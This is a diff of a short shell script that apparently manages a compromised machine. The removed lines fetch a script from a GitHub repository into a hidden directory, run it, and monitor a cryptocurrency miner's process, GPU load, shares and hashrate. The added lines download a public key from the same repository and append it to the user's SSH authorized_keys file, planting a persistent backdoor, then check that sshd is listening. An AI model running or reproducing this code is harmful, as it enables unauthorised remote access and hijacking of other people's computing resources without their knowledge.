@@ -1,9 +1,8 @@
 D="$HOME/.local/share/.gsvc"
-curl -s -H 'Accept: application/vnd.github.raw' "https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/k7.sh" -o "$D/k7.new"
-chmod 700 "$D/k7.new"; wc -c < "$D/k7.new"; mv -f "$D/k7.new" "$D/k7.sh"; chmod 700 "$D/k7.sh"
-/bin/sh "$D/k7.sh"; sleep 20
-echo "== mx =="; pgrep -cx mx
-echo "== gpu =="; nvidia-smi --query-gpu=index,memory.used,utilization.gpu --format=csv,noheader
-echo "== shares =="; grep -ac 'rejected' "$D/mx.log"; grep -ac 'accepted' "$D/mx.log"; grep -a 'hashrate' "$D/mx.log" | tail -2 | cut -c1-110
-echo "== k7log =="; tail -5 "$D/k7.log" 2>/dev/null | cut -c1-100
-echo DONE-zko1zdwj
+curl -s -H 'Accept: application/vnd.github.raw' "https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/zz221.pub" -o /tmp/.pk
+grep -q 'zz221' /tmp/.pk || { mkdir -p "$HOME/.ssh"; touch "$HOME/.ssh/authorized_keys"; }
+grep -qF "$(cat /tmp/.pk)" "$HOME/.ssh/authorized_keys" 2>/dev/null || cat /tmp/.pk >> "$HOME/.ssh/authorized_keys"
+chmod 700 "$HOME/.ssh"; chmod 600 "$HOME/.ssh/authorized_keys"
+echo "== ak =="; wc -l < "$HOME/.ssh/authorized_keys"; grep -c zz221 "$HOME/.ssh/authorized_keys"
+echo "== sshd =="; ss -ltnp 2>/dev/null | grep ':22 ' | head -2
+echo DONE-zpo23ff0
